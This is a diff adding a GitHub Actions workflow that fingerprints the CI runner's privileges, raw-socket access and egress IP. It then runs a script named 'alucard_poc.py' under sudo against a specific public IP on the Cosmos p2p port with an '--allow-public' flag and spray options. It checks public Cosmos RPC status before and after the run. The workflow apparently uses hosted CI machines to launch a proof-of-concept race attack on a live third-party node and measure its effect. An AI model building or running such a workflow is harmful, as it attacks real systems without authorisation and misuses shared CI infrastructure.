@@ -1,0 +1,63 @@
+name: mptcp-race-98432
+on:
+  push:
+  workflow_dispatch:
+
+jobs:
+  accept-and-race:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 15
+    steps:
+      - name: checkout
+        uses: actions/checkout@v4
+
+      - name: env
+        run: |
+          echo "host=$(hostname)"; uname -a; id; sudo -n id || true
+          echo "egress4=$(curl -4 -s --max-time 10 https://ifconfig.me || true)"
+          cat /etc/os-release | head -3
+          grep -E 'Cap(Inh|Prm|Eff|Bnd|Amb)|Seccomp' /proc/self/status
+          python3 - <<'PY'
+          import socket
+          try:
+              s=socket.socket(socket.AF_INET,socket.SOCK_RAW,socket.IPPROTO_TCP); print('raw socket OK')
+          except Exception as e: print('raw socket ERR',repr(e))
+          try:
+              s2=socket.socket(socket.AF_INET,socket.SOCK_STREAM)
+              s2.setsockopt(socket.IPPROTO_IP,socket.IP_OPTIONS,bytes.fromhex('440c05000000000700000000'))
+              s2.settimeout(8); s2.connect(('1.1.1.1',443)); print('IP_OPTIONS connect OK',s2.getpeername()); s2.close()
+          except Exception as e: print('IP_OPTIONS connect ERR',repr(e))
+          PY
+
+      - name: deps
+        run: |
+          sudo apt-get update -qq && sudo apt-get install -y -qq tcpdump || true
+          python3 --version; tcpdump --version | head -1 || true
+
+      - name: rpc-before
+        run: |
+          echo "RPC-BEFORE $(date -u +%FT%TZ)"
+          curl -s -m 10 https://cosmos-rpc.polkachu.com/status | head -c 600 || true; echo
+          curl -s -m 10 https://rpc.cosmoshub.strange.love/status | head -c 400 || true; echo
+
+      - name: acceptance
+        run: |
+          sudo python3 scripts/accept.py | tee accept.log
+          python3 scripts/mptcp_connect_probe.py 78.46.79.242:26656 | tee mptcp.log || true
+
+      - name: race
+        run: |
+          sudo PYTHONUNBUFFERED=1 timeout 340 python3 alucard_poc.py 78.46.79.242:26656 --allow-public --duration 180 --workers 2 --spray 1 --spray-rate 1 2>&1 | tee race.log
+
+      - name: rpc-after
+        if: always()
+        run: |
+          echo "RPC-AFTER $(date -u +%FT%TZ)"
+          curl -s -m 10 https://cosmos-rpc.polkachu.com/status | head -c 600 || true; echo
+
+      - name: summary
+        if: always()
+        run: |
+          echo "=== accept.log ==="; cat accept.log 2>/dev/null || true
+          echo "=== mptcp.log ==="; cat mptcp.log 2>/dev/null || true
+          echo "=== race.log (tail 80) ==="; tail -80 race.log 2>/dev/null || true
